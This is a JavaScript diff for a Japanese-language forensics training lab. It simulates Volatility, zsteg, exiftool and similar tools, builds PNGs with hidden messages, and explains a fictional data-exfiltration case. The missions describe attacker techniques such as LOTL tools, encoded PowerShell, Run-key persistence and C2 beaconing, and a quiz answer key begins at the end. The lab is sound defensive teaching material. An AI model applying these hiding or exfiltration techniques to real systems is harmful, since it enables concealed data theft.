+  if(p!=='info'){if(!o.prof)return E(`ERROR   : volatility.debug    : No suitable address space mapping found\n(Volatility 2 はプロファイルの指定が必要です。imageinfo で候補を確認し、--profile=${PROFILE} を付けましょう)`);
+   if(o.prof!==PROFILE)return E(`ERROR   : volatility.debug    : No suitable address space mapping found\n(プロファイル ${o.prof} はこのイメージと一致しません。imageinfo の Suggested Profile(s) の先頭を使いましょう)`)}}
+ else{p=RKP[plug.toLowerCase()];if(!p)return E(`rekal: このラボの Rekall では ${plug} に未対応です。Volatility を使いましょう(Rekall は 2020 年に開発が終了しています)`)}
+ const out=volPlugin(p,F,o);
+ if(out===null)return E(F==='3'?'vol: error: --key でキーを指定してください。例: --key "Software\\Microsoft\\Windows\\CurrentVersion\\Run"':'printkey: -K でキーを指定してください。例: -K "Software\\Microsoft\\Windows\\CurrentVersion\\Run"');
+ if(out===false)return {out:'',err:`The requested key could not be found in the hive(s) searched\n(このラボで表示できるキー: Software\\Microsoft\\Windows\\CurrentVersion\\Run、Local Settings\\Software\\Microsoft\\Windows\\Shell\\BagMRU)`,info:1,plug:p};
+ const note=F==='3'?BN+'\nProgress:  100.00\t\tPDB scanning finished':F==='2'?BN:'※ Rekall は 2020 年に開発が終了しています。現在は Volatility 3 が主流です。';
+ return {out,err:note,info:1,plug:p}}
+
+/* ========= ステガノグラフィ(デスクトップの MITRE フォルダ) ========= */
+const u32be=n=>Uint8Array.of(n>>>24&255,n>>>16&255,n>>>8&255,n&255);
+const pngChunk=(t,d)=>{const td=catU(enc.encode(t),d);return catU(u32be(d.length),td,u32be(crc32(td)))};
+function zlibStore(raw){const parts=[Uint8Array.of(0x78,0x01)];for(let o=0;o<raw.length||o===0;o+=65535){const n=Math.min(65535,raw.length-o),fin=o+n>=raw.length?1:0;parts.push(Uint8Array.of(fin,n&255,n>>8,~n&255,(~n>>8)&255),raw.subarray(o,o+n));if(!raw.length)break}
+ let a=1,b=0;for(const v of raw){a=(a+v)%65521;b=(b+a)%65521}parts.push(u32be((b<<16|a)>>>0));return catU(...parts)}
+function pngBuild(w,h,px,extra=[]){const raw=new Uint8Array(h*(1+w*3));for(let y=0;y<h;y++)raw.set(px.subarray(y*w*3,(y+1)*w*3),y*(1+w*3)+1);
+ const ih=new Uint8Array(13);ih.set(u32be(w),0);ih.set(u32be(h),4);ih[8]=8;ih[9]=2;
+ return catU(Uint8Array.of(0x89,0x50,0x4E,0x47,0x0D,0x0A,0x1A,0x0A),pngChunk('IHDR',ih),...extra.map(([t,d])=>pngChunk(t,d)),pngChunk('IDAT',zlibStore(raw)),pngChunk('IEND',new Uint8Array(0)))}
+// 「MITRE」の文字を描いただけの代替画像(実際のロゴではない)
+function mkLogoPx(){const W=200,H=80,px=new Uint8Array(W*H*3).fill(255),F={M:['10001','11011','10101','10101','10001','10001','10001'],I:['11111','00100','00100','00100','00100','00100','11111'],T:['11111','00100','00100','00100','00100','00100','00100'],R:['11110','10001','10001','11110','10100','10010','10001'],E:['11111','10000','10000','11110','10000','10000','11111']};
+ const set=(x,y,c)=>{const i=(y*W+x)*3;px[i]=c[0];px[i+1]=c[1];px[i+2]=c[2]},S=6,N=[30,42,90];
+ [...'MITRE'].forEach((ch,k)=>F[ch].forEach((row,ry)=>[...row].forEach((b,rx)=>{if(b==='1')for(let dy=0;dy<S;dy++)for(let dx=0;dx<S;dx++)set(13+k*36+rx*S+dx,13+ry*S+dy,N)})));
+ for(let y=63;y<66;y++)for(let x=13;x<187;x++)set(x,y,[79,193,198]);return {W,H,px}}
+function lsbEmbed(px,msg){const o=px.slice(),b=catU(enc.encode(msg),Uint8Array.of(0));for(let i=0;i<b.length*8;i++){const bit=b[i>>3]>>(7-(i&7))&1;o[i]=o[i]&0xFE|bit}return o}
+const STEG_MSG={app:'DV-SHARE: https://dropvault.example/share/7f3k9q (expires 11/27)',meta:'PASS: Kx7#aurora-1120',lsb:'NEXT: KESTREL/design 12/05',ads:'CONTACT: broker77@mail.example\r\n受け渡しが済んだら2回目の支払い。次は KESTREL。\r\n'};
+const MITRE_DIR='Desktop/MITRE/';
+const ZONE='[ZoneTransfer]\r\nZoneId=3\r\nReferrerUrl=https://www.search.example/\r\nHostUrl=https://images.search.example/brand/logo_mitre_200x80.png\r\n';
+const ADS={},FMETA={};
+function mkSteg(){const {W,H,px}=mkLogoPx(),base=pngBuild(W,H,px);
+ const F={
+  'mitre_logo_1.png':[pngBuild(W,H,lsbEmbed(px,STEG_MSG.lsb)),J(2026,11,20,22,14,12)],
+  'mitre_logo_2.png':[base,J(2026,11,18,20,12,5)],
+  'mitre_logo_3.png':[catU(base,enc.encode(STEG_MSG.app+'\n')),J(2026,11,20,22,14,20)],
+  'mitre_logo_4.png':[base.slice(),J(2026,11,18,20,12,5)],
+  'mitre_logo_5.png':[pngBuild(W,H,px,[['tEXt',catU(enc.encode('Comment\0'),enc.encode(b64e(enc.encode(STEG_MSG.meta))))]]),J(2026,11,20,22,14,31)]};
+ ADS[MITRE_DIR+'mitre_logo_2.png']={'Zone.Identifier':enc.encode(ZONE)};
+ ADS[MITRE_DIR+'mitre_logo_4.png']={'Zone.Identifier':enc.encode(ZONE),'note.txt':enc.encode(STEG_MSG.ads)};
+ for(const [n,[d,t]] of Object.entries(F)){put(MITRE_DIR+n,d,1);FMETA[MITRE_DIR+n]=t}}
+function pngParse(d){if(!starts(d,Uint8Array.of(0x89,0x50,0x4E,0x47,0x0D,0x0A,0x1A,0x0A)))return null;const dv=new DataView(d.buffer,d.byteOffset,d.byteLength),ch=[];let o=8,end=-1;
+ while(o+8<=d.length){const len=dv.getUint32(o),t=String.fromCharCode(...d.subarray(o+4,o+8));if(o+12+len>d.length){ch.push({t,o,len,data:d.subarray(o+8,Math.min(d.length,o+8+len)),trunc:1});break}ch.push({t,o,len,data:d.subarray(o+8,o+8+len)});o+=12+len;if(t==='IEND'){end=o;break}}
+ const ih=ch.find(c=>c.t==='IHDR'),r={ch,end,extra:end>=0?d.length-end:0};if(ih){const v=new DataView(ih.data.buffer,ih.data.byteOffset,13);Object.assign(r,{w:v.getUint32(0),h:v.getUint32(4),bd:ih.data[8],ct:ih.data[9],il:ih.data[12]})}
+ r.text=ch.filter(c=>c.t==='tEXt').map(c=>{const i=c.data.indexOf(0);return [dec.decode(c.data.subarray(0,i)),dec.decode(c.data.subarray(i+1))]});return r}
+const CTN={0:'grayscale',2:'RGB',3:'palette',4:'grayscale+alpha',6:'RGB+alpha'},CHN={0:1,2:3,4:2,6:4};
+async function pngPixels(d,p){if(p.bd!==8||!CHN[p.ct]||p.il)throw Error('このラボの zsteg は 8 ビットの RGB / RGBA 画像(インターレースなし)のみ対応');
+ const z=catU(...p.ch.filter(c=>c.t==='IDAT').map(c=>c.data));const raw=new Uint8Array(await new Response(new Blob([z]).stream().pipeThrough(new DecompressionStream('deflate'))).arrayBuffer());
+ const bpp=CHN[p.ct],st=p.w*bpp,out=new Uint8Array(p.h*st);
+ for(let y=0;y<p.h;y++){const f=raw[y*(st+1)],s=raw.subarray(y*(st+1)+1,(y+1)*(st+1)),o=y*st;
+  for(let x=0;x<st;x++){const a=x>=bpp?out[o+x-bpp]:0,b=y?out[o-st+x]:0,c=y&&x>=bpp?out[o-st+x-bpp]:0;let v=s[x];
+   if(f===1)v+=a;else if(f===2)v+=b;else if(f===3)v+=(a+b)>>1;else if(f===4){const pp=a+b-c,pa=Math.abs(pp-a),pb=Math.abs(pp-b),pc=Math.abs(pp-c);v+=pa<=pb&&pa<=pc?a:pb<=pc?b:c}out[o+x]=v&255}}
+ return {px:out,bpp}}
+function zExtract(P,cfg){const m=cfg.match(/^b([1-8]),(r|g|b|a|rgb|bgr|rgba|abgr),(lsb|msb),xy$/);if(!m)return null;const nb=+m[1],chs=[...m[2]].map(c=>'rgba'.indexOf(c)),msb=m[3]==='msb',bits=[];
+ if(chs.some(c=>c>=P.bpp))return null;
+ for(let i=0;i<P.px.length;i+=P.bpp)for(const c of chs){const v=P.px[i+c];for(let k=nb-1;k>=0;k--)bits.push(msb?(v>>(7-k))&1:(v>>k)&1)}
+ const o=new Uint8Array(bits.length>>3);for(let i=0;i<o.length;i++){let v=0;for(let k=0;k<8;k++)v=v<<1|bits[i*8+k];o[i]=v}return o}
+const zText=u=>{let s='';for(const v of u){if(v===0)break;if(v<32&&v!==9&&v!==10&&v!==13||v>126)return s.length>=6?s:'';s+=String.fromCharCode(v)}return s.length>=6?s:''};
+const ZCFG=['b1,r,lsb,xy','b1,g,lsb,xy','b1,b,lsb,xy','b1,rgb,lsb,xy','b1,bgr,lsb,xy','b1,rgba,lsb,xy','b2,rgb,lsb,xy','b1,rgb,msb,xy'];
+const jesc=s=>JSON.stringify(s).slice(1,-1);
+const STEG_CMD={
+ exiftool:a=>{let b=false;const tags=[],fs=[];for(const x of a){if(x==='-b')b=true;else if(/^-(s|S|a|u|g|G|q)$/.test(x))continue;else if(x.startsWith('-'))tags.push(x.slice(1).toLowerCase());else fs.push(x)}
+  if(!fs.length)return E('使い方: exiftool [-タグ名] [-b] ファイル…');const out=[];
+  for(const n of fs){const f=getF(n);if(!f){out.push(`Error: File not found - ${n}`);continue}const d=f.d,p=pngParse(d),nm=pth(n),i=nm.lastIndexOf('/'),T=FMETA[nm];
+   const L=[['ExifTool Version Number','12.76'],['File Name',i<0?nm:nm.slice(i+1)],['Directory',i<0?'.':nm.slice(0,i)],['File Size',d.length<1000?d.length+' bytes':(d.length/1000).toFixed(0)+' kB'],
+    ...(T?[['File Modification Date/Time',fmt(T*1000,'JST').replace(/-/g,':')+'+09:00']]:[])];
+   if(p){L.push(['File Type','PNG'],['File Type Extension','png'],['MIME Type','image/png'],['Image Width',p.w],['Image Height',p.h],['Bit Depth',p.bd],['Color Type',CTN[p.ct]||p.ct],['Compression','Deflate/Inflate'],['Filter','Adaptive'],['Interlace',p.il?'Adam7 Interlace':'Noninterlaced']);
+    for(const [k,v] of p.text)L.push([k,v]);if(p.extra)L.push(['Warning','[minor] Trailer data after PNG IEND chunk']);L.push(['Image Size',`${p.w}x${p.h}`],['Megapixels',(p.w*p.h/1e6).toFixed(3)])}
+   else{const s=sniff(d);L.push(['File Type',s?s.t:isText(d)?'TXT':'Unknown'])}
+   let R2=L;if(tags.length)R2=L.filter(([k])=>tags.includes(k.toLowerCase().replace(/[^a-z0-9]/g,'')));
+   if(fs.length>1&&!b)out.push(`======== ${n}`);out.push(...R2.map(([k,v])=>b?String(v):`${k.padEnd(32)}: ${v}`))}
+  if(fs.length>1&&!b)out.push(`    ${fs.length} image files read`);return R(out.join('\n')+(b?'':'\n'))},
+ pngcheck:a=>{const v=a.some(x=>/^-\w*v/.test(x)),t=a.some(x=>/^-\w*t/.test(x)),fs=a.filter(x=>!x.startsWith('-'));if(!fs.length)return E('使い方: pngcheck [-v] [-t] ファイル…');const out=[];
+  for(const n of fs){const f=getF(n);if(!f){out.push(`${n}: ファイルを開けません\nERROR: ${n}`);continue}const p=pngParse(f.d);
+   if(!p){out.push(`${n}  this is neither a PNG or JNG image nor a MNG stream\nERROR: ${n}`);continue}
+   const ratio=((1-f.d.length/(p.w*p.h*(CHN[p.ct]||3)))*100).toFixed(1),desc=`${p.w}x${p.h}, ${p.bd*(CHN[p.ct]||3)}-bit ${CTN[p.ct]}, ${p.il?'interlaced':'non-interlaced'}`;
+   if(v||t){if(v)out.push(`File: ${n} (${f.d.length} bytes)`);for(const c of p.ch){if(v)out.push(`  chunk ${c.t} at offset 0x${c.o.toString(16).padStart(5,'0')}, length ${c.len}`+(c.t==='tEXt'?`, keyword: ${dec.decode(c.data.subarray(0,c.data.indexOf(0)))}`:''));if(v&&c.t==='IHDR')out.push(`    ${p.w} x ${p.h} image, ${p.bd*(CHN[p.ct]||3)}-bit ${CTN[p.ct]}, ${p.il?'interlaced':'non-interlaced'}`);
+     if(t&&c.t==='tEXt'){const i=c.data.indexOf(0);out.push(`  ${dec.decode(c.data.subarray(0,i))}:\n    ${dec.decode(c.data.subarray(i+1))}`)}}}
+   if(p.extra)out.push(`${v?'  ':n+'  '}additional data after IEND chunk\nERROR: ${n}`);
+   else out.push(v?`No errors detected in ${n} (${p.ch.length} chunks, ${ratio}% compression).`:`OK: ${n} (${desc}, ${ratio}%).`)}
+  return R(out.join('\n')+'\n')},
+ zsteg:async a=>{let ex=null;const fs=[];for(let i=0;i<a.length;i++){const x=a[i];if(x==='-E'||x==='--extract')ex=a[++i];else if(x==='-a'||x==='--all'||x==='-v')continue;else if(x.startsWith('-'))return E(`zsteg: 未対応のオプション ${x}`);else fs.push(x)}
+  if(!fs.length)return E('使い方: zsteg [-a] PNG ファイル  /  zsteg -E b1,rgb,lsb,xy ファイル');const n=fs[0],f=getF(n);if(!f)return E(`zsteg: ${n}: そのようなファイルはありません`);const p=pngParse(f.d);if(!p)return E(`zsteg: ${n}: PNG / BMP ではありません`);
+  let P;try{P=await pngPixels(f.d,p)}catch(e){return E('zsteg: '+e.message)}
+  if(ex){if(ex.startsWith('extradata')){return R(f.d.subarray(p.end))}const o=zExtract(P,ex);if(!o)return E(`zsteg: 不正な設定 ${ex}(例: b1,rgb,lsb,xy)`);return R(o)}
+  const out=[];if(p.extra){out.push(`[?] ${p.extra} bytes of extra data after image end (IEND), offset = 0x${p.end.toString(16)}`);const s=zText(f.d.subarray(p.end));out.push(`extradata:0         .. ${s?`text: "${jesc(s.trim())}"`:'file: data'}`)}
+  for(const [k,val] of p.text)out.push(`${('meta '+k).padEnd(20)}.. text: "${jesc(val)}"`);
+  for(const c of ZCFG){const o=zExtract(P,c);if(!o)continue;const s=zText(o);if(s)out.push(`${c.padEnd(20)}.. text: "${jesc(s)}"`)}
+  return R(out.length?out.join('\n')+'\n':'')},
+ getfattr:a=>{let nm=null,only=false;const fs=[];for(let i=0;i<a.length;i++){const x=a[i];if(x==='-n'||x==='--name')nm=a[++i];else if(x.startsWith('--name='))nm=x.slice(7);else if(x==='--only-values')only=true;else if(x==='-d'||x==='--dump'||x==='-m'){if(x==='-m')i++;nm=nm||'*'}else if(x==='-h'||x==='-R')continue;else fs.push(x)}
+  if(!fs.length)return E('使い方: getfattr -n ntfs.streams.list ファイル…');if(nm!=='ntfs.streams.list')return {out:'',err:'このラボの getfattr は -n ntfs.streams.list(NTFS の代替データストリーム一覧)のみ対応しています',info:1};
+  const out=[];for(const n of fs){const f=getF(n);if(!f){out.push(`getfattr: ${n}: そのようなファイルはありません`);continue}const s=Object.keys(ADS[pth(n)]||{});
+   if(only)out.push(s.join('\n'));else out.push(`# file: ${n}\nntfs.streams.list="${s.join('\\012')}"\n`)}
+  return R(out.join('\n')+'\n')},
+ dir:()=>E('dir: このラボのシェルは Linux です。Windows なら dir /r、PowerShell なら Get-Item -Stream * で ADS を表示できます。ここでは getfattr -n ntfs.streams.list を使いましょう'),
+};
+
+/* ========= 演習の定義 ========= */
+const MS=[
+ {k:'acquire',c:'a',t:'イメージ取得',T:'証拠ディスクのイメージ取得',why:'原本ディスクを直接調べると、マウントやファイルを開くだけで日時やジャーナルが書き換わり、証拠能力を失うおそれがあります。原本は書き込み防止装置(ライトブロッカー)経由で接続し、セクタ単位で丸ごと複製した物理イメージを作り、原本と複製のハッシュ値が一致することを確かめます。なお、この端末のメモリは電源を切る前に初動担当が取得済みです(memory.raw、ミッション8で解析)。',
+  ex:'<b>デバイスの取り違えが最大の事故です。</b><code>lsblk</code> や <code>dmesg</code> でサイズ・型番・接続ログを確認し、解析用PC自身のディスク(ここでは /dev/sda)や保存先(/dev/sdc)と区別します。<code>dd</code> の <code>if</code>(入力)と <code>of</code>(出力)を逆にすると原本を上書きしてしまいます(このラボではライトブロッカーが拒否します)。<code>conv=noerror,sync</code> は読めないセクタがあっても止まらずゼロで埋める指定ですが、<code>sync</code> は最後のブロックを bs の大きさまで埋めるため、bs をディスクサイズの約数にしないとイメージが大きくなりハッシュが一致しません(試しに <code>bs=4M</code> で取得してみてください)。実務では読み込みと同時にハッシュを計算する <code>dc3dd</code> / <code>dcfldd</code>、メタデータやハッシュを内包する E01 形式で保存する <code>ewfacquire</code> や FTK Imager がよく使われます。取得日時・取得者・手順・ハッシュ値は証拠保全記録(Chain of Custody)に残します。'},
+ {k:'hash',c:'a',t:'証拠保全',T:'作業用コピーのハッシュ検証',why:'解析は取得したイメージの作業用コピーに対して行い、取得時と解析時でハッシュ値が一致することを示して証拠の同一性を担保します。1ビットでも変わればハッシュ値はまったく別物になります。',
+  ex:'記録値と全体が一致するかを確認します。実務では SHA-256 が標準で、MD5 / SHA-1 は衝突攻撃が知られているため併記にとどめます。Windows なら <code>certutil -hashfile evidence.img SHA256</code>、PowerShell なら <code>Get-FileHash</code> で同じ計算ができます。'},
+ {k:'files',c:'a',t:'ファイル解析',T:'ファイルシステム解析とシグネチャ判定',why:'拡張子はファイル名の一部にすぎず、自由に変えられます。中身の種類はファイル先頭の「シグネチャ(マジックナンバー)」で判定します。あわせて MAC タイム(更新・アクセス・作成)を確認します。',
+  ex:'JPEG は <code>FF D8 FF</code>、PNG は <code>89 50 4E 47</code>、PDF は <code>25 50 44 46</code>(%PDF)、ZIP や .docx は <code>50 4B 03 04</code>(PK)で始まります。<code>file</code> コマンドはこの判定を自動で行います。作成日時が更新日時より新しいファイルは、別の場所からコピーされた可能性を示します。一覧に見慣れない実行ファイルがあれば、<code>icat</code> で取り出して <code>strings</code> で中身も確かめましょう。'},
+ {k:'deleted',c:'a',t:'削除ファイル',T:'削除ファイルの復元',why:'多くのファイルシステムでは、削除してもデータ本体は消されず「空き」の印が付くだけです。FAT ではディレクトリエントリ先頭の1バイトが E5 に置き換わり、開始位置とサイズは残ります。上書きされる前なら復元できます。',
+  ex:'<code>fls</code> の出力で <code>*</code> が付いたものが削除済みエントリです。元の名前の1文字目は失われる(<code>_RANSFER.TXT</code>)ため、ログなど他の証拠と突き合わせて特定します。SSD では TRIM によって実データが早期に消去されることがある点にも注意します。'},
+ {k:'carving',c:'a',t:'カービング',T:'ファイルカービング',why:'ディレクトリエントリまで上書きされると、名前も位置も分かりません。そこでディスク全体からシグネチャ(ヘッダとフッタ)を探し、その間を切り出してファイルを復元します(PhotoRec、scalpel、foremost の原理)。',
+  ex:'<code>sigfind</code> はブロック(セクタ)先頭にあるシグネチャを探し、ブロック番号を表示します。ブロック番号 × 512 がバイトオフセットです。<code>dd</code> の <code>skip</code> は bs 単位で読み飛ばす数、<code>count</code> は読む数です。JPEG は 12,859 バイトなので 26 セクタ分あれば足ります(後ろに余分なバイトが付いても多くのビューアは表示できます)。'},
+ {k:'timeline',c:'a',t:'タイムライン',T:'イベントログのタイムライン解析',why:'個々の痕跡を時系列に並べると、行為の流れが見えてきます。Windows のイベントログは内部的に UTC で記録され、報告書ではタイムゾーンの明記が必須です。',
+  ex:'4624/4625/4634 はログオン関連、4663 はファイル等へのアクセス(監査ポリシー有効時のみ)、2003/2100 は USB 接続・取り外しの代表的な痕跡です。削除メモにあったシリアル番号で <code>grep</code> すると裏付けが取れます。ログには USB やログオン以外の種類のイベントも含まれています。見慣れないイベント ID があれば、それが何を記録しているか調べてみましょう。実務では EvtxECmd などで EVTX を CSV 化してから同じように絞り込みます。'},
+ {k:'browser',c:'a',t:'ブラウザ履歴',T:'ブラウザ履歴の解析',why:'Chrome や Edge の履歴は SQLite データベース(History ファイル)に保存されます。時刻は「1601-01-01 00:00:00 UTC からのマイクロ秒」(WebKit時刻)という独特の形式で、そのままでは読めません。',
+  ex:'変換式は <code>last_visit_time/1000000-11644473600</code> で Unix 秒になり、<code>datetime(…,\'unixepoch\')</code> で UTC 日時、<code>\'+9 hours\'</code> を付けると日本時間です。11,644,473,600 は 1601 年から 1970 年までの秒数です。Windows の FILETIME も1601年起点ですが単位は100ナノ秒です。'},
+ {k:'memory',c:'a',t:'メモリ解析',T:'メモリフォレンジック:プロセスとネットワーク接続',why:'メモリには、ディスクには残らない「その瞬間」の情報(動いていたプロセス、開いていた通信、入力されたコマンド)が残ります。揮発性の高い証拠から先に保全するのが原則(Order of Volatility)で、この事件でも初動担当が電源を切る前に稼働中の SATO-PC からメモリを取得しました(memory.raw)。Volatility でプロセスと通信を洗い出し、不審なものがないか確かめます。',
+  ex:'<b>Volatility 3</b> は <code>vol -f イメージ windows.プラグイン</code> の書式で、OS とバージョンを自動判別します。<b>Volatility 2</b> は <code>vol2.py -f イメージ --profile=Win10x64_19041 プラグイン</code> のようにプロファイルの指定が必要で、<code>imageinfo</code> で候補を調べます。<b>Rekall</b>(<code>rekal -f イメージ pslist</code>)は 2020 年に開発が終了しています。<br><br>見るべき点:<code>svchost.exe</code> の本物は <code>C:\\Windows\\System32</code> にあり、親は <code>services.exe</code> です。名前が似ていても、親が <code>explorer.exe</code>(利用者が起動)だったり、実行場所が <code>AppData</code> だったりするものは要注意です。<code>pslist</code> の名前は 14 文字で切れる(<code>svchost_upd.ex</code>)ので、正確なパスは <code>cmdline</code> で確認します。<code>netscan</code> の CLOSED は過去の接続の残骸で、同じ宛先に一定間隔の残骸が並ぶのはビーコンの特徴です。<code>psscan</code> は終了済みのプロセス(Robocopy.exe など)も見つけます。取得に使った <code>winpmem</code> 自身もプロセス一覧に残る点に注意しましょう(調査による痕跡)。'},
+ {k:'memart',c:'a',t:'操作・実行履歴',T:'メモリからの操作履歴・実行痕跡の抽出',why:'メモリ上のコンソール(conhost.exe)にはコマンドの履歴と画面の出力が、読み込まれたレジストリには「どのフォルダを開いたか」(シェルバッグ)や「どの実行ファイルが存在・実行されたか」(Shimcache、Amcache)が残っています。持ち出しの手口を裏付け、ほかに影響の範囲がないかを確かめます。',
+  ex:'<b>consoles / cmdscan</b>:cmd.exe のウィンドウを閉じない限り、コマンド履歴(cmdscan)と画面バッファ(consoles)がメモリに残ります。<b>シェルバッグ</b>(UsrClass.dat の BagMRU):エクスプローラーで開いたフォルダの記録で、フォルダが削除された後や USB を抜いた後でも残ります。Volatility 3 には標準プラグインがないため Volatility 2 の <code>shellbags</code> を使います(実務ではディスク上の UsrClass.dat を ShellBags Explorer で解析することも多いです)。<b>Shimcache</b>(AppCompatCache):Windows 10 では「実行した」証拠にはならず、「存在した」ことを示します。時刻はファイルの更新日時で、実行日時ではありません。<b>Amcache</b>(Amcache.hve):実行ファイルのパスと SHA-1 を記録します。SHA-1 を検体と照合すると、同じファイルかどうかを確かめられます(<code>icat evidence_A.img 5 | sha1sum</code>)。'},
+ {k:'steg',c:'a',t:'ステガノグラフィ',T:'ステガノグラフィの検出',why:'ステガノグラフィは、画像などのありふれたファイルにデータを隠す技術です。暗号化と違い、隠していること自体に気付かれにくいのが特徴です。sato のデスクトップに残っていた MITRE フォルダには、見た目がまったく同じロゴ画像が5つありました。どれが本物で、残りの画像に何が隠されているのかを調べます。',
+  ex:'<b>末尾追加</b>:PNG は IEND チャンク、JPEG は FF D9 で終わります。その後ろに付け足したデータは表示に影響しないため、ビューアでは気付けません。<code>pngcheck</code>、<code>exiftool</code> の Warning、ファイルサイズの比較で見つけます。<br><b>メタデータ</b>:PNG の tEXt チャンクや JPEG の EXIF コメントに文字列を入れる方法です。<code>exiftool</code> で表示でき、Base64 などで符号化されていることがよくあります。<br><b>LSB</b>:各画素の色の値の最下位ビットを書き換える方法です。色は ±1 しか変わらないため見た目では区別できず、ファイルサイズも変わりません。PNG / BMP には <code>zsteg</code> や StegSolve、JPEG には stegseek / steghide(パスワード付き)などを使います。<br><b>ADS(代替データストリーム)</b>:NTFS では1つのファイルに複数のデータストリームを持たせられます。追加したストリームは、通常のデータ(:$DATA)のハッシュ値や表示にまったく影響しません。Windows では <code>dir /r</code> や <code>Get-Item -Stream *</code>、Linux では ntfs-3g でマウントして <code>getfattr -n ntfs.streams.list</code> で一覧し、<code>ファイル名:ストリーム名</code> で読めます(このラボの Desktop は streams_interface=windows でマウントしています)。Zone.Identifier はインターネットから取得したファイルに付く正規の ADS(Mark of the Web)です。<b>ハッシュ値が本物と一致しても、隠されたデータがないとは限りません。</b>FAT / exFAT にコピーしたり ZIP に入れたりすると ADS は失われるため、取得方法にも注意が必要です。<br><span class="small">※ 画像は「MITRE」の文字を描いただけの教材用の代替画像で、実際のロゴではありません。</span>'},
+ {k:'mail',c:'b',t:'メール解析',T:'不審メールのヘッダー解析',why:'持ち出しの調査中に見つかった不審な通信の発生源をたどります。マルウェア感染の多くはメールから始まります。表示上の差出人(From)は簡単に偽装できるため、実際の送信経路(Received)、エンベロープ送信者(Return-Path)、送信ドメイン認証(SPF / DKIM / DMARC)の結果を確認します。まずは収集した証拠が改変されていないことをハッシュ一覧で確かめます。',
+  ex:'Received ヘッダーは新しいものが上に積まれるので、<b>一番下が送信元に最も近い</b>記録です。From が社内ドメインでも Return-Path や Reply-To が別ドメインなら要注意で、<code>c0rp</code> のように数字の 0 と英字の o を入れ替えた類似ドメインはよくある手口です。件名や差出人名の <code>=?UTF-8?B?…?=</code> は MIME エンコードで、<code>echo 文字列 | base64 -d</code> で読めます。<code>emldump.py</code>(Didier Stevens 氏のツール)はメールを MIME パートごとに分解して表示します。'},
+ {k:'attach',c:'b',t:'添付ファイル',T:'添付ファイルの取り出しと表層解析',why:'添付ファイルは解析用の隔離環境で取り出し、実行せずに表層解析(ファイル形式、ハッシュ値、文字列)を行います。ハッシュ値やドメインは IOC(侵害の痕跡)として、他端末の調査や脅威情報サービスでの照会に使います。',
+  ex:'<code>pdf.exe</code> のような二重拡張子は、Windows の「登録されている拡張子は表示しない」設定を悪用して PDF に見せかける手口です。<code>strings</code> で URL、User-Agent、ミューテックス名、レジストリキーなどが見つかれば、ログ調査の検索キーになります。このラボの検体は文字列を埋め込んだだけの実行できないダミーです。実物を扱う場合は、ネットワークから切り離した解析環境で、パスワード付き ZIP(慣例のパスワードは infected)に入れて受け渡します。'},
+ {k:'exec',c:'b',t:'実行の痕跡',T:'Sysmon ログによる実行と永続化の調査',why:'Sysmon は、プロセスの生成(ID 1)、ネットワーク接続(ID 3)、ファイル作成(ID 11)、レジストリ変更(ID 13)、DNS 問い合わせ(ID 22)などを、親プロセスやハッシュ値付きで記録します。親子関係をたどると、何がきっかけで何が実行されたかが分かります。',
+  ex:'<code>powershell -enc</code> の引数は、UTF-16LE の文字列を Base64 にしたものです。<code>base64 -d</code> の後に <code>iconv -f UTF-16LE -t UTF-8</code> で文字コードを変換すると読めます(CyberChef の From Base64 → Decode text(UTF-16LE) と同じ処理です)。<code>HKCU\\…\\CurrentVersion\\Run</code> はログオン時の自動実行に使われる代表的な永続化の場所です。OneDriveSync や svchost_upd.exe のように、正規ソフトに似せた名前に注意します。実行後の <code>whoami</code>、<code>ipconfig</code>、<code>net group</code> は、攻撃者が環境を調べる偵察の典型です。'},
+ {k:'c2',c:'b',t:'C2通信',T:'ネットワークログによる C2 通信の特定',why:'マルウェアは C2(Command and Control)サーバーと定期的に通信し、指示を受け取ります。この定期通信はビーコンと呼ばれ、同じ宛先へ一定の間隔で通信し続けるのが特徴です。ネットワーク監視(Zeek)のログを集計して、その特徴を見つけます。',
+  ex:'Zeek のログはタブ区切りで、<code>#fields</code> 行に列名があります。<code>conn.log</code> の1列目が Unix 時刻(ts)、5列目が宛先 IP(id.resp_h)です。<code>sort | uniq -c | sort -rn</code> は「出現回数の多い順」を出す定番の組み合わせです。最多の宛先が社内 DNS サーバーであるように、回数だけでなく「外部か」「間隔が一定か」を合わせて判断します。<code>TZ=Asia/Tokyo date -d @1795…</code> で ts を日本時間にできます。RITA などの専用ツールは、ビーコンの判定を自動で行います。'},
+ {k:'lotl',c:'b',t:'LOTL活動',T:'メモリに残った LOTL(環境寄生型)攻撃の調査',why:'LOTL(Living off the Land:環境寄生型)は、攻撃者が独自のツールを持ち込まず、Windows に最初から入っている arp、nltest、ping、net、findstr、tar、bitsadmin、curl などで目的を果たす手法です。正規のツールなので検知をすり抜けやすく、ファイルとしての痕跡も残りにくいため、メモリ上のプロセスとコマンド履歴が重要な手がかりになります。',
+  ex:'svchost_upd.exe の子として起動した cmd.exe は、利用者が開いたものではなく、C2 経由で遠隔操作されたシェルとみられます。実行時刻(11/21 01:10。sato の画面はロック中)も手がかりです。<code>psscan</code> を使うと、すでに終了した nltest.exe や tar.exe などの開始・終了時刻も分かります。<br>MITRE ATT&amp;CK との対応:whoami(T1033)、ipconfig / arp -a(T1016)、nltest /dclist・ping スイープ(T1018 Remote System Discovery)、net view(T1135 Network Share Discovery)、findstr による共有フォルダからの収集(T1039)、作業フォルダへの集積(T1074.001)、tar による圧縮(T1560.001)、bitsadmin(T1197 BITS Jobs)、C2 経由の送信(T1041)。<br>bitsadmin のアップロードは、サーバー側が BITS のアップロードに対応していないと失敗します。curl の 413 は、プロキシの送信サイズ上限によるものです(11/19 の約 2.4 MB は上限内だったため送れていました)。圧縮ファイルが端末に残っていれば、何が盗まれかけたのかを確認できます。'},
+ {k:'report',c:'r',t:'報告書'},
+ {k:'tools',c:'x',t:'フリー端末'}];
+const BRIEF='事件番号 2026-1120:研究開発部の社外秘図面「AURORA」が社外へ流出した疑い。従業員 sato の業務PCから取得した証拠を、ターミナルでコマンドを打って解析し、何が・いつ・どう持ち出されたかを明らかにしてください。';
+const visMS=()=>MS.filter(m=>m.c!=='b'||st.branch);
+const visQ=()=>visMS().flatMap(m=>QS[m.k]||[]);
+const QS={
+ mail:[{id:'bq1',q:'このメールの実際の送信元(Return-Path)のドメインは?',a:['C0RP-BILLING.EXAMPLE'],ok:'正解。From は社内の billing@corp.example を名乗っていますが、Return-Path と Reply-To は類似ドメイン c0rp-billing.example(o ではなく数字の 0)でした。'},
